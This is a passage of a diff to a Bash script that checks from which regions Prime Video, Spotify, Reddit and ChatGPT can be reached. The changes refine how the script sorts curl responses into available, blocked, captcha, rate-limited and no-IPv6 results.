-        [[ "$stack" == "6" ]] && printf 'noipv6|||http_000\n' || printf 'bad|||http_000\n'
+    if [[ -z "$code" || "$code" == "000" || $rc -eq 28 || $rc -eq 18 ]]; then
+        [[ "$stack" == "6" && ( -z "$code" || "$code" == "000" ) && ( $rc -eq 6 || $rc -eq 7 ) ]] && printf 'noipv6|||http_000\n' || printf 'bad|||http_000\n'
         return 0
     fi
 
@@ -9377,17 +13429,27 @@ classify_amazon_pv_response() {
     # Extract territory from RequestContext (present on both storefront and ATVServiceRestricted pages)
     local reg=""
     if [[ -n "$body_f" && -s "$body_f" ]]; then
-        reg=$(LC_ALL=C grep -oE '\\?"currentTerritory\\?"[[:space:]]*:[[:space:]]*\\?"[A-Za-z]{2}\\?"' "$body_f" 2>/dev/null \
-            | head -n 1 | grep -oE '[A-Za-z]{2}\\?"$' | tr -d '\\"' || true)
+        reg=$(LC_ALL=C grep -oE '\\?["'\'']?currentTerritory\\?["'\'']?[[:space:]]*:[[:space:]]*\\?["'\''][A-Za-z]{2}\\?["'\'']' "$body_f" 2>/dev/null \
+            | head -n 1 | grep -oE '[A-Za-z]{2}\\?["'\'']$' | tr -d '\\"'\''' || true)
         reg="${reg^^}"
         [[ "$reg" == "UK" ]] && reg="GB"
         [[ "$reg" =~ ^(XX|ZZ|EU|AP)$ ]] && reg=""
     fi
 
+    # 0. Upstream 5xx server error takes precedence over any residual body tokens
+    if [[ "$code" =~ ^5[0-9]{2}$ ]]; then
+        printf 'bad|%s||http_%s\n' "$reg" "$code"
+        return 0
+    fi
+
     # 1. Amazon automated-access CAPTCHA / AWS WAF JS or CAPTCHA challenge
-    if [[ "$waf_act" == *"captcha"* || "$waf_act" == *"challenge"* || "$code" == "202" || "$code" == "429" ]] || \
+    if [[ "$waf_act" == *"captcha"* || "$waf_act" == *"challenge"* || "$code" == "202" ]] || \
        { [[ -n "$body_f" && -s "$body_f" ]] && LC_ALL=C grep -qiE 'api-services-support@amazon\.com|/errors/validateCaptcha|opfcaptcha\.amazon\.com|awsWafCookieDomainList|gokuProps' "$body_f" 2>/dev/null; }; then
         printf 'captcha|%s||amazon_waf\n' "$reg"
+        return 0
+    fi
+    if [[ "$code" == "429" ]]; then
+        printf 'limited|%s||http_429\n' "$reg"
         return 0
     fi
 
@@ -9402,9 +13464,10 @@ classify_amazon_pv_response() {
     fi
 
     # 3. Service-restricted roadblock:
-    #    - Followed URL path segment /servicerestricted (e.g. /servicerestricted or /region/eu/ServiceRestricted)
-    #    - Modern DVWebNode/Fogg pageType ATVServiceRestricted / route service-restricted-roadblock
-    #    - Legacy "isServiceRestricted": true
+    #    - Followed URL path segment /servicerestricted or /service-restricted (e.g. /region/eu/ServiceRestricted)
+    #    - Modern DVWebNode/Fogg pageType='ATVServiceRestricted' / subPageType='ServiceRestricted' / ATVGeoRestricted
+    #    - Escaped or unescaped route name/path/template service-restricted(-roadblock) or /*/servicerestricted
+    #    - Legacy isServiceRestricted / isGeoRestricted: true / !0 or explicit roadblock heading copy
     local is_restricted=0
     if [[ -n "$eff_url" ]]; then
         local url_no_q="${eff_url%%\?*}"
@@ -9415,12 +13478,12 @@ classify_amazon_pv_response() {
         else
             path_only="/"
         fi
-        if [[ "${path_only,,}" =~ (^|/)servicerestricted(/|$) ]] && [[ "$code" =~ ^2[0-9]{2}$ ]]; then
+        if [[ "${path_only,,}" =~ (^|/)(service[-_]?restricted|georestricted)(/|$) ]] && ! [[ "$code" =~ ^5[0-9]{2}$ ]]; then
             is_restricted=1
         fi
     fi
     if ((is_restricted == 0)) && [[ -n "$body_f" && -s "$body_f" ]]; then
-        if LC_ALL=C grep -qE "pageType['\"\\\\[:space:]:]+ATVServiceRestricted|\"name\"[[:space:]]*:[[:space:]]*\"service-restricted-roadblock\"|\"path\"[[:space:]]*:[[:space:]]*\"(/hp/video)?/servicerestricted\"|\\\\?\"isServiceRestricted\\\\?\"[[:space:]]*:[[:space:]]*true([^A-Za-z0-9_]|$)" "$body_f" 2>/dev/null; then
+        if LC_ALL=C grep -qiE "(sub)?pageType['\"\\\\=[:space:]:]+(ATV)?(Service|Geo)Restricted|\\\\?[\"']name\\\\?[\"'][[:space:]]*:[[:space:]]*\\\\?[\"']service-restricted(-roadblock)?\\\\?[\"']|\\\\?[\"']path\\\\?[\"'][[:space:]]*:[[:space:]]*\\\\?[\"'](/[a-z0-9/_-]+)?/service[-_]?restricted/?\\\\?[\"']|\\\\?[\"']template(Name)?\\\\?[\"'][[:space:]]*:[[:space:]]*\\\\?[\"'][^\"'\\\\]*service[-_]?restricted|\\\\?[\"']?(isServiceRestricted|isGeoRestricted|serviceRestricted)\\\\?[\"']?[[:space:]]*[:=][[:space:]]*(true|!0)([^A-Za-z0-9_]|$)|Service area restriction|Prime Video is not available in your (location|country|region)|This service is unavailable in your (country|region|location)|service-restricted-roadblock|atv-service-restricted" "$body_f" 2>/dev/null; then
             is_restricted=1
         fi
     fi
@@ -9439,7 +13502,13 @@ classify_amazon_pv_response() {
         return 0
     fi
 
-    # 5. Embargoed / officially suspended Prime Video territories guard
+    # 5. Maintenance / outage pages take precedence over residual territory context
+    if LC_ALL=C grep -qiE 'Website Temporarily Unavailable|Service Unavailable' "$body_f" 2>/dev/null; then
+        printf 'bad|||pv_unavailable\n'
+        return 0
+    fi
+
+    # 6. Embargoed / officially suspended Prime Video territories guard
     case "$reg" in
         CN)
             printf 'cn|CN||restricted_territory\n'
@@ -9454,23 +13523,17 @@ classify_amazon_pv_response() {
         return 0
     fi
 
-    if LC_ALL=C grep -qiE 'Website Temporarily Unavailable|Service Unavailable' "$body_f" 2>/dev/null; then
-        printf 'bad|||pv_unavailable\n'
-    elif LC_ALL=C grep -qiE 'dv-web-global-store-data|DVWebNode|primevideo' "$body_f" 2>/dev/null; then
-        printf 'no|||missing_territory\n'
-    else
-        printf 'bad|||unrecognized_200\n'
-    fi
+    printf 'bad|||missing_territory\n'
 }
 
 probe_media_amazon() {
     local stack="$1" out="$2"
-    if [[ "$stack" == "6" && -z "$(resolve_aaaa "www.primevideo.com")" ]]; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" && -z "$(resolve_aaaa "www.primevideo.com")" ]]; then
         write_media_res "$out" "noipv6" "" "" "no_aaaa"
         return 0
     fi
     local mth
-    mth=$(check_dns_unlock_method "www.primevideo.com")
+    mth=$(check_dns_unlock_method "www.primevideo.com" "$stack")
 
     local hdr_f="${out}.h" body_f="${out}.b"
     local meta="" code="" eff_url="" rc=0
@@ -9504,10 +13567,10 @@ probe_media_amazon() {
     done
 
     local st="" reg="" out_mth="" det=""
-    if [[ ( -z "$code" || "$code" == "000" ) && "$stack" == "6" && $rc -eq 6 ]]; then
+    if [[ ( -z "$code" || "$code" == "000" ) && "$stack" == "6" && ( $rc -eq 6 || $rc -eq 7 ) ]]; then
         st="noipv6"; reg=""; out_mth=""; det="no_aaaa"
     else
-        IFS='|' read -r st reg out_mth det <<<"$(classify_amazon_pv_response "$stack" "$mth" "$code" "$eff_url" "$hdr_f" "$body_f")"
+        IFS='|' read -r st reg out_mth det <<<"$(classify_amazon_pv_response "$stack" "$mth" "$code" "$eff_url" "$hdr_f" "$body_f" "$rc")"
     fi
     rm -f "$hdr_f" "$body_f"
     write_media_res "$out" "$st" "$reg" "$out_mth" "$det"
@@ -9516,30 +13579,51 @@ probe_media_amazon() {
 probe_media_spotify() {
     local stack="$1" out="$2"
     local mth
-    mth=$(check_dns_unlock_method "www.spotify.com")
-    local res code eff_url
-    res=$(curl_s "$stack" "https://www.spotify.com/signup" -sL -o /dev/null --max-time 10 -A "$UA_CHROME" \
-        -w '%{http_code}|%{url_effective}' 2>/dev/null || true)
-    code="${res%%|*}"
-    eff_url="${res#*|}"
-    if [[ -z "$code" || "$code" == "000" ]]; then
+    mth=$(check_dns_unlock_method "www.spotify.com" "$stack")
+    local raw meta code="" eff_url="" body="" rc=0
+    raw=$(curl_s "$stack" "https://www.spotify.com/signup" -sSL --compressed --max-time 10 -A "$UA_CHROME" \
+        -w "\n_META_:%{http_code}|%{url_effective}" 2>/dev/null) || rc=$?
+    meta=$(printf '%s\n' "$raw" | grep '^_META_:' | tail -n 1 | tr -d '\r' || true)
+    if [[ "$meta" =~ ^_META_:([0-9]+)\|(.*)$ ]]; then
+        code="${BASH_REMATCH[1]}"
+        eff_url="${BASH_REMATCH[2]}"
+    fi
+    body=$(printf '%s' "$raw" | sed '/^_META_:/d')
+    if [[ -z "$code" || "$code" == "000" || $rc -eq 28 || $rc -eq 18 ]]; then
+        [[ "$stack" == "6" && ( -z "$code" || "$code" == "000" ) && ( $rc -eq 6 || $rc -eq 7 ) ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
+        return
+    fi
+    if [[ "$code" == "429" ]]; then
+        write_media_res "$out" "limited" "" "$mth"
+        return
+    fi
+    if [[ "$code" =~ ^5[0-9]{2}$ ]]; then
         write_media_res "$out" "bad" "" ""
         return
     fi
-    if [[ "$eff_url" == *"why-not-available"* || "$code" == "403" || "$code" == "451" ]]; then
+    local eff_lc="${eff_url,,}"
+    if [[ -n "$eff_lc" ]] && ! [[ "$eff_lc" =~ ^https?://([^/?#]+\.)?spotify\.com([/:?#]|$) ]]; then
+        write_media_res "$out" "bad" "" ""
+        return
+    fi
+    if [[ "$eff_lc" == *"why-not-available"* || "$eff_lc" == *"/int/signup"* || "$code" == "403" || "$code" == "451" ]]; then
         write_media_res "$out" "no" "" ""
         return
     fi
     local reg=""
-    if [[ "$eff_url" =~ spotify\.com/([a-z]{2})(-[a-z]{2,4})?/signup ]]; then
+    if [[ "$eff_lc" =~ spotify\.com/([a-z]{2})(-[a-z]{2,4})?/signup ]]; then
         reg="${BASH_REMATCH[1]^^}"
         [[ "$reg" == "UK" ]] && reg="GB"
-        [[ "$reg" == "IN" && "$eff_url" == *"/int/"* ]] && reg=""
+        [[ "$reg" == "IN" && "$eff_lc" == *"/int/"* ]] && reg=""
     fi
-    if [[ "$eff_url" == *"/int/signup"* ]]; then
-        write_media_res "$out" "no" "" ""
-    elif [[ "$code" == "200" ]]; then
-        write_media_res "$out" "yes" "${reg:-US}" "$mth"
+    if [[ -z "$reg" && -n "$body" ]]; then
+        reg=$(printf '%s' "$body" | grep -oiE '"(market|userCountry)"[[:space:]]*:[[:space:]]*"[A-Za-z]{2}"' | head -n 1 | grep -oE '[A-Za-z]{2}"$' | tr -d '"' | tr '[:lower:]' '[:upper:]' || true)
+        [[ "$reg" == "UK" ]] && reg="GB"
+        [[ "$reg" =~ ^(XX|ZZ|EU|AP)$ ]] && reg=""
+    fi
+    if [[ "$code" == "200" && "$eff_lc" == *"/signup"* ]] && [[ "${body,,}" == *"spotify"* ]] && \
+       ! grep -qiE '(<title>|<title>[^<]*[^A-Za-z])(Sign[[:space:]-]*in|Log[[:space:]-]*in)(</title>|[^A-Za-z<][^<]*</title>)' <<<"$body"; then
+        write_media_res "$out" "yes" "$reg" "$mth"
     else
         write_media_res "$out" "bad" "" ""
     fi
@@ -9548,31 +13632,40 @@ probe_media_spotify() {
 probe_media_reddit() {
     local stack="$1" out="$2"
     local mth
-    mth=$(check_dns_unlock_method "www.reddit.com")
+    mth=$(check_dns_unlock_method "www.reddit.com" "$stack")
     local -a extra_res=()
-    if [[ "$stack" == "6" && -z "$RAW_PROXY" ]] && command -v dig >/dev/null 2>&1; then
+    if [[ "$stack" == "6" && -z "$RAW_PROXY" ]]; then
         local v6_ip
-        v6_ip=$(dig +short +time=2 AAAA reddit.com 2>/dev/null | grep ':' | head -n 1)
-        [[ -z "$v6_ip" ]] && v6_ip=$(dig +short +time=2 AAAA dualstack.reddit.map.fastly.net 2>/dev/null | grep ':' | head -n 1)
+        v6_ip=$(resolve_aaaa "www.reddit.com")
         if [[ -n "$v6_ip" ]]; then
             extra_res=(--resolve "www.reddit.com:443:[${v6_ip}]")
         fi
     fi
 
     # Use TLS 1.3 + HTTP/2 matching Chrome 159 JA4 fingerprint so Fastly does not false-flag clean IPs
-    local home_c chat_resp chat_c html reg=""
-    home_c=$(curl_s "$stack" "https://www.reddit.com/" -sSL -o /dev/null --http2 --tlsv1.3 --max-time 8 \
+    local home_raw home_meta home_c="" home_u="" home_b="" chat_resp chat_meta chat_c="" chat_u="" html reg="" rc_h=0 rc_c=0
+    home_raw=$(curl_s "$stack" "https://www.reddit.com/" -sSL --http2 --tlsv1.3 --compressed --max-time 8 \
         "${extra_res[@]}" -A "$UA_CHROME" \
         -H "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8" \
         -H "Accept-Language: en-US,en;q=0.9" \
         -H "Sec-CH-UA: $SEC_CH_UA" -H "Sec-CH-UA-Full-Version-List: $SEC_CH_UA_FULL_VERSION_LIST" \
         -H "Sec-CH-UA-Mobile: ?0" -H 'Sec-CH-UA-Platform: "Windows"' \
         -H "Sec-Fetch-Dest: document" -H "Sec-Fetch-Mode: navigate" -H "Sec-Fetch-Site: none" -H "Sec-Fetch-User: ?1" \
-        -w '%{http_code}' 2>/dev/null || true)
-    if [[ -z "$home_c" || "$home_c" == "000" ]]; then
-        home_c=$(curl_s "$stack" "https://www.reddit.com/" -sSL -o /dev/null --max-time 8 \
-            "${extra_res[@]}" -A "$UA_CHROME" -w '%{http_code}' 2>/dev/null || true)
+        -w "\n_META_:%{http_code}|%{url_effective}" 2>/dev/null) || rc_h=$?
+    home_meta=$(printf '%s\n' "$home_raw" | grep '^_META_:' | tail -n 1 | tr -d '\r' || true)
+    if [[ "$home_meta" =~ ^_META_:([0-9]+)\|(.*)$ ]]; then
+        home_c="${BASH_REMATCH[1]}"; home_u="${BASH_REMATCH[2]}"
     fi
+    if [[ -z "$home_c" || "$home_c" == "000" ]]; then
+        rc_h=0
+        home_raw=$(curl_s "$stack" "https://www.reddit.com/" -sSL --compressed --max-time 8 \
+            "${extra_res[@]}" -A "$UA_CHROME" -w "\n_META_:%{http_code}|%{url_effective}" 2>/dev/null) || rc_h=$?
+        home_meta=$(printf '%s\n' "$home_raw" | grep '^_META_:' | tail -n 1 | tr -d '\r' || true)
+        if [[ "$home_meta" =~ ^_META_:([0-9]+)\|(.*)$ ]]; then
+            home_c="${BASH_REMATCH[1]}"; home_u="${BASH_REMATCH[2]}"
+        fi
+    fi
+    home_b=$(printf '%s' "$home_raw" | sed '/^_META_:/d')
 
     chat_resp=$(curl_s "$stack" "https://www.reddit.com/svc/shreddit/reddit-chat" -sSL --http2 --tlsv1.3 --compressed --max-time 8 \
         "${extra_res[@]}" -A "$UA_CHROME" \
@@ -9581,85 +13674,251 @@ probe_media_reddit() {
         -H "Sec-CH-UA: $SEC_CH_UA" -H "Sec-CH-UA-Full-Version-List: $SEC_CH_UA_FULL_VERSION_LIST" \
         -H "Sec-CH-UA-Mobile: ?0" -H 'Sec-CH-UA-Platform: "Windows"' \
         -H "Sec-Fetch-Dest: empty" -H "Sec-Fetch-Mode: cors" -H "Sec-Fetch-Site: same-origin" \
-        -w "\n%{http_code}" 2>/dev/null || true)
-    chat_c=$(printf '%s' "$chat_resp" | tail -n 1 | tr -d '\r')
-    if [[ -z "$chat_c" || "$chat_c" == "000" ]]; then
-        chat_resp=$(curl_s "$stack" "https://www.reddit.com/svc/shreddit/reddit-chat" -sSL --compressed --max-time 8 \
-            "${extra_res[@]}" -A "$UA_CHROME" -H "Referer: https://www.reddit.com/" -w "\n%{http_code}" 2>/dev/null || true)
-        chat_c=$(printf '%s' "$chat_resp" | tail -n 1 | tr -d '\r')
+        -w "\n_META_:%{http_code}|%{url_effective}" 2>/dev/null) || rc_c=$?
+    chat_meta=$(printf '%s\n' "$chat_resp" | grep '^_META_:' | tail -n 1 | tr -d '\r' || true)
+    if [[ "$chat_meta" =~ ^_META_:([0-9]+)\|(.*)$ ]]; then
+        chat_c="${BASH_REMATCH[1]}"; chat_u="${BASH_REMATCH[2]}"
     fi
-    html=$(printf '%s' "$chat_resp" | sed '$d')
-    reg=$(printf '%s' "$html" | grep -oE 'country="[A-Z]{2}"' | head -n 1 | cut -d'"' -f2)
+    if [[ -z "$chat_c" || "$chat_c" == "000" ]]; then
+        rc_c=0
+        chat_resp=$(curl_s "$stack" "https://www.reddit.com/svc/shreddit/reddit-chat" -sSL --compressed --max-time 8 \
+            "${extra_res[@]}" -A "$UA_CHROME" -H "Referer: https://www.reddit.com/" -w "\n_META_:%{http_code}|%{url_effective}" 2>/dev/null) || rc_c=$?
+        chat_meta=$(printf '%s\n' "$chat_resp" | grep '^_META_:' | tail -n 1 | tr -d '\r' || true)
+        if [[ "$chat_meta" =~ ^_META_:([0-9]+)\|(.*)$ ]]; then
+            chat_c="${BASH_REMATCH[1]}"; chat_u="${BASH_REMATCH[2]}"
+        fi
+    fi
+    ((rc_h == 28 || rc_h == 18)) && home_c="000"
+    ((rc_c == 28 || rc_c == 18)) && chat_c="000"
+    html=$(printf '%s' "$chat_resp" | sed '/^_META_:/d')
+    reg=$(printf '%s\n%s' "$html" "$home_b" | grep -oE 'country="[A-Z]{2}"' | head -n 1 | cut -d'"' -f2 || true)
 
-    if [[ "$home_c" == "200" && "$chat_c" == "200" ]]; then
+    local home_ok=0 chat_ok=0
+    if [[ "$home_c" == "200" ]] && { [[ -z "$home_u" ]] || [[ "${home_u,,}" =~ ^https?://([^/?#]+\.)?reddit\.com([/:?#]|$) ]]; } && \
+       [[ "${home_b,,}" == *"shreddit"* || "${home_b,,}" == *"reddit"* ]] && ! [[ "${home_u,,}" == *"/login"* ]]; then
+        home_ok=1
+    fi
+    if [[ "$chat_c" == "200" ]] && { [[ -z "$chat_u" ]] || [[ "${chat_u,,}" =~ ^https?://([^/?#]+\.)?reddit\.com([/:?#]|$) ]]; } && \
+       [[ "${html,,}" == *"shreddit"* || "${html,,}" == *"reddit"* || -n "$reg" ]] && ! [[ "${chat_u,,}" == *"/login"* ]]; then
+        chat_ok=1
+    fi
+
+    if ((home_ok == 1 && chat_ok == 1)); then
         write_media_res "$out" "yes" "$reg" "$mth"
-    elif [[ "$home_c" == "200" && "$chat_c" != "403" && "$chat_c" != "429" ]]; then
-        write_media_res "$out" "yes" "$reg" "$mth"
-    elif [[ "$home_c" == "200" || "$chat_c" == "200" ]]; then
+    elif ((home_ok == 1 || chat_ok == 1)); then
         write_media_res "$out" "limited" "$reg" "$mth"
-    elif [[ "$home_c" == "403" || "$chat_c" == "403" || "$home_c" == "451" ]]; then
-        write_media_res "$out" "no" "" ""
     elif [[ "$home_c" == "429" || "$chat_c" == "429" ]]; then
         write_media_res "$out" "limited" "$reg" "$mth"
+    elif [[ "$home_c" == "403" || "$chat_c" == "403" || "$home_c" == "451" || "$chat_c" == "451" ]]; then
+        write_media_res "$out" "no" "" ""
+    elif [[ ( -z "$home_c" || "$home_c" == "000" ) && ( -z "$chat_c" || "$chat_c" == "000" ) && "$stack" == "6" && ( $rc_h -eq 6 || $rc_h -eq 7 ) ]]; then
+        write_media_res "$out" "noipv6" "" ""
     else
         write_media_res "$out" "bad" "" ""
     fi
 }
 
 # ----------------------------- AI & Search Probes -----------------------------
+# Pure 3-state classifier for ChatGPT Web Compliance API + iOS App Gateway (status|region|method|detail)
+# Rejects HTTP 5xx / 000 / Cloudflare challenges instead of defaulting non-keyword error pages to yes.
+classify_chatgpt_probe() {
+    local stack="$1" mth="$2" cc="${3^^}" c1="${4:-000}" b1="$5" c2="${6:-000}" b2="$7" rc1="${8:-0}" rc2="${9:-0}"
+    [[ "$cc" =~ ^(XX|ZZ|T1)$ ]] && cc=""
+
+    _cgpt_ep_state() {
+        local c="$1" b="$2" mode="$3"
+        [[ -z "$c" || "$c" == "000" ]] && { printf 'err'; return; }
+        local bl="${b,,}"
+        if [[ "$c" =~ ^(403|503)$ ]] && [[ "$bl" == *"just a moment..."* || "$b" == *"__cf_chl_"* || "$b" == *"/cdn-cgi/challenge-platform/"* || "$bl" == *"attention required! | cloudflare"* ]]; then
+            printf 'captcha'; return
+        fi
+        if [[ "$c" =~ ^5[0-9]{2}$ ]]; then
+            printf 'err'; return
+        fi
+        if [[ "$bl" == *"unsupported_country"* || "$bl" == *"not available in your country"* || "$bl" == *"unable to load site"* || "$bl" == *"disallowed_isp"* || "$bl" == *"connected to a disallowed"* ]]; then
+            printf 'block'; return
+        fi
+        if [[ "$mode" == "app" ]] && { [[ "$b" == *"VPN"* ]] || [[ "$bl" =~ something[[:space:]]+went[[:space:]]+wrong.*(vpn|proxy|isp) ]]; }; then
+            printf 'block'; return
+        fi
+        if [[ "$c" == "429" || "$bl" == *'"rate_limit"'* || "$bl" == *"too many requests"* ]]; then
+            printf 'limited'; return
+        fi
+        if [[ "$c" == "403" || "$c" == "451" ]]; then
+            printf 'block'; return
+        fi
+        local b_trim="${b#"${b%%[![:space:]]*}"}"
+        if [[ "$mode" == "web" ]]; then
+            if [[ "$b_trim" == "{"* ]]; then
+                if [[ "$c" == "200" ]] && jq -e 'type == "object" and ((has("cookie_consent_required") and (.cookie_consent_required | type == "boolean")) or (has("need_cookie_consent") and (.need_cookie_consent | type == "boolean")))' <<<"$b" >/dev/null 2>&1; then
+                    printf 'ok'; return
+                fi
+                if [[ "$c" == "401" ]] && jq -e 'type == "object" and (has("error") or has("detail"))' <<<"$b" >/dev/null 2>&1; then
+                    printf 'ok'; return
+                fi
+            fi
+        else
+            if [[ "$b_trim" == "{"* ]]; then
+                local j_info="" j_ok="0" j_st="" j_err="" j_known="0"
+                j_info=$(jq -r 'if type == "object" then [
+                    "1",
+                    (.status // "" | tostring | ascii_downcase),
+                    ((.error.code // .code // .error.type // "") | tostring | ascii_downcase),
+                    (if (has("status") or has("detail") or has("error") or has("message")) then "1" else "0" end)
+                ] | join("|") else "0|||0" end' <<<"$b" 2>/dev/null || echo "0|||0")
+                IFS='|' read -r j_ok j_st j_err j_known <<<"$j_info"
+                if [[ "$j_st" == *"unsupported"* || "$j_st" == *"block"* || "$j_st" == *"disallow"* || \
+                      "$j_err" == *"unsupported"* || "$j_err" == *"block"* || "$j_err" == *"disallow"* ]]; then
+                    printf 'block'; return
+                fi
+                if [[ "$j_st" == *"maintenance"* || "$j_st" == *"outage"* ]]; then
+                    printf 'err'; return
+                fi
+                if [[ "$c" =~ ^(200|401|404)$ && "$j_ok" == "1" && "$j_known" == "1" ]]; then
+                    printf 'ok'; return
+                fi
+            elif [[ "$c" == "404" && "$bl" == *"not found"* && "$bl" != *"<html"* ]]; then
+                printf 'ok'; return
+            fi
+        fi
+        printf 'err'
+    }
+
+    ((rc1 == 28 || rc1 == 18)) && c1="000"
+    ((rc2 == 28 || rc2 == 18)) && c2="000"
+    local web_st app_st b1_lc="${b1,,}" b2_lc="${b2,,}" b2_status=""
+    web_st=$(_cgpt_ep_state "$c1" "$b1" "web")
+    app_st=$(_cgpt_ep_state "$c2" "$b2" "app")
+    local b2_trim="${b2#"${b2%%[![:space:]]*}"}"
+    if [[ "$b2_trim" == "{"* ]]; then
+        b2_status=$(jq -r 'if type == "object" then (.status // "" | tostring | ascii_downcase) else "" end' <<<"$b2" 2>/dev/null || true)
+    fi
+
+    if [[ "$web_st" == "err" && "$app_st" == "err" ]]; then
+        if [[ "$stack" == "6" && ( -z "$c1" || "$c1" == "000" ) && ( -z "$c2" || "$c2" == "000" ) && -z "$cc" && ( $rc1 -eq 6 || $rc1 -eq 7 || $rc1 -eq 0 ) ]]; then
+            printf 'noipv6|||http_000\n'
+        else
+            printf 'bad|%s||http_%s_%s\n' "$cc" "${c1:-000}" "${c2:-000}"
+        fi
+        return 0
+    fi
+
+    if [[ "$b1_lc" == *"unsupported_country"* || "$b1_lc" == *"not available in your country"* || "$b1_lc" == *"unsupported_region"* || \
+          "$b2_lc" == *"unsupported_country"* || "$b2_lc" == *"not available in your country"* || "$b2_lc" == *"unsupported_region"* ]]; then
+        [[ "$cc" == "CN" ]] && printf 'cn|CN||unsupported_region\n' || printf 'no|%s||unsupported_region\n' "$cc"
+        return 0
+    fi
+
+    case "$cc" in
+        CN)
+            printf 'cn|CN||unsupported_region\n'; return 0 ;;
+        HK|MO|RU|BY|IR|KP|SY|CU)
+            printf 'no|%s||unsupported_region\n' "$cc"; return 0 ;;
+    esac
+
+    if [[ "$web_st" == "ok" && "$app_st" == "ok" ]]; then
+        printf 'yes|%s|%s|http_200\n' "$cc" "$mth"
+    elif [[ "$web_st" == "ok" && ( "$app_st" == "block" || "$app_st" == "captcha" ) ]]; then
+        printf 'web|%s|%s|app_restricted\n' "$cc" "$mth"
+    elif [[ "$app_st" == "ok" && ( "$web_st" == "block" || "$web_st" == "captcha" ) ]]; then
+        # server_status/v1 is a non-geo-gated pre-auth plane; do not let it override a blocked web compliance gate
+        if [[ "$b2_status" == "normal" ]]; then
+            if [[ "$web_st" == "captcha" ]]; then
+                printf 'captcha|%s||cf_challenge\n' "$cc"
+            else
+                [[ "$cc" == "CN" ]] && printf 'cn|CN||blocked\n' || printf 'no|%s||blocked\n' "$cc"
+            fi
+        else
+            printf 'app|%s|%s|web_restricted\n' "$cc" "$mth"
+        fi
+    elif [[ "$web_st" == "err" && "$app_st" == "ok" && "$b2_status" == "normal" ]]; then
+        printf 'bad|%s||http_%s_%s\n' "$cc" "${c1:-000}" "${c2:-000}"
+    elif [[ "$web_st" == "ok" || "$app_st" == "ok" ]]; then
+        printf 'limited|%s|%s|partial_ok\n' "$cc" "$mth"
+    elif [[ "$web_st" == "limited" || "$app_st" == "limited" ]]; then
+        printf 'limited|%s||http_429\n' "$cc"
+    elif [[ "$web_st" == "captcha" || "$app_st" == "captcha" ]]; then
+        printf 'captcha|%s||cf_challenge\n' "$cc"
+    else
+        [[ "$cc" == "CN" ]] && printf 'cn|CN||blocked\n' || printf 'no|%s||blocked\n' "$cc"
+    fi
+}
+
 probe_ai_chatgpt() {
     local stack="$1" out="$2"
     local mth
-    mth=$(check_dns_unlock_method "chatgpt.com")
-    local r1 r2 trace cc
-    r1=$(curl_s "$stack" "https://api.openai.com/compliance/cookie_requirements" -sS --max-time 10 \
-        -A "$UA_CHROME" -H "authorization: Bearer null" \
-        -H "origin: https://platform.openai.com" -H "referer: https://platform.openai.com/" 2>/dev/null || true)
-    r2=$(curl_s "$stack" "https://ios.chat.openai.com/" -sS --max-time 10 -A "$UA_CHROME" 2>/dev/null || true)
-    trace=$(curl_s "$stack" "https://chatgpt.com/cdn-cgi/trace" -sS --max-time 6 -A "$UA_CHROME" 2>/dev/null || true)
-    cc=$(printf '%s\n' "$trace" | sed -n 's/^loc=//p' | head -n 1)
+    mth=$(check_dns_unlock_method "chatgpt.com" "$stack")
+    local ua_ios="ChatGPT/1.2024.352 (iOS 18.2; iPhone16,2; build 12345)"
+    local f1="${out}.1" f2="${out}.2" ft="${out}.tr" rc1_f="${out}.rc1" rc2_f="${out}.rc2"
+    (
+        local rc=0
+        curl_s "$stack" "https://api.openai.com/compliance/cookie_requirements" -sS --max-time 10 \
+            -A "$UA_CHROME" -H "authorization: Bearer null" \
+            -H "origin: https://platform.openai.com" -H "referer: https://platform.openai.com/" \
+            -w "\n_CODE_:%{http_code}" >"$f1" 2>/dev/null || rc=$?
+        printf '%d' "$rc" >"$rc1_f"
+    ) &
+    (
+        local rc=0
+        curl_s "$stack" "https://ios.chat.openai.com/public-api/mobile/server_status/v1" -sS --max-time 10 -A "$ua_ios" \
+            -w "\n_CODE_:%{http_code}" >"$f2" 2>/dev/null || rc=$?
+        printf '%d' "$rc" >"$rc2_f"
+    ) &
+    (
+        curl_s "$stack" "https://chatgpt.com/cdn-cgi/trace" -sS --max-time 6 -A "$UA_CHROME" >"$ft" 2>/dev/null || true
+    ) &
+    wait
 
-    if [[ -z "$r1" && -z "$r2" ]]; then
-        write_media_res "$out" "bad" "" ""
-        return
-    fi
+    local raw1="" raw2="" trace="" c1="000" b1="" c2="000" b2="" cc="" rc1=0 rc2=0
+    [[ -f "$f1" ]] && raw1=$(cat "$f1")
+    [[ -f "$f2" ]] && raw2=$(cat "$f2")
+    [[ -f "$ft" ]] && trace=$(cat "$ft")
+    [[ -f "$rc1_f" ]] && rc1=$(cat "$rc1_f")
+    [[ -f "$rc2_f" ]] && rc2=$(cat "$rc2_f")
+    rm -f "$f1" "$f2" "$ft" "$rc1_f" "$rc2_f"
 
-    local blk_web=0 blk_app=0
-    [[ "$r1" == *"unsupported_country"* || "$r1" == *"not available in your country"* ]] && blk_web=1
-    [[ "$r2" == *"VPN"* || "$r2" == *"unsupported_country"* || "$r2" == *"disallowed_isp"* ]] && blk_app=1
+    c1=$(printf '%s\n' "$raw1" | sed -n 's/^_CODE_:\([0-9]*\).*/\1/p' | tail -n 1)
+    b1=$(printf '%s' "$raw1" | sed '/^_CODE_:/d')
+    c2=$(printf '%s\n' "$raw2" | sed -n 's/^_CODE_:\([0-9]*\).*/\1/p' | tail -n 1)
+    b2=$(printf '%s' "$raw2" | sed '/^_CODE_:/d')
+    cc=$(printf '%s\n' "$trace" | sed -n 's/^loc=//p' | head -n 1 | tr -d '\r')
 
-    # Known OpenAI unsupported regions fallback if API returned empty
-    case "$cc" in
-        CN|HK|MO|RU|BY|IR|KP|SY|CU) blk_web=1; blk_app=1 ;;
-    esac
-
-    if [[ $blk_web -eq 0 && $blk_app -eq 0 ]]; then
-        write_media_res "$out" "yes" "$cc" "$mth"
-    elif [[ $blk_web -eq 0 && $blk_app -eq 1 ]]; then
-        write_media_res "$out" "web" "$cc" "$mth"
-    elif [[ $blk_web -eq 1 && $blk_app -eq 0 ]]; then
-        write_media_res "$out" "app" "$cc" "$mth"
-    else
-        [[ "$cc" == "CN" ]] && write_media_res "$out" "cn" "CN" "" || write_media_res "$out" "no" "$cc" ""
-    fi
+    local st="" reg="" out_mth="" det=""
